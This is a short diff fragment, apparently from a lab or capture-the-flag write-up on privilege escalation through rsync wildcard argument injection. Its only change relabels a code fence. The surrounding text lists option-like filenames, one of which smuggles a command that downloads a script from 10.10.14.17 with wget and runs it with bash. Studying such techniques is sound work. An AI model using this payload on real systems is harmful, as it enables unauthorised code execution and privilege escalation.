@@ -57,7 +57,7 @@ If root runs `rsync -az * backup:/srv/`, your shell spawns on the remote side.
 
 Create **separate files** for each token (short options parse per-character):
 
-```
+```text
 -T
 -TT wget 10.10.14.17 -O s.sh; bash s.sh; echo x
 data.pcap
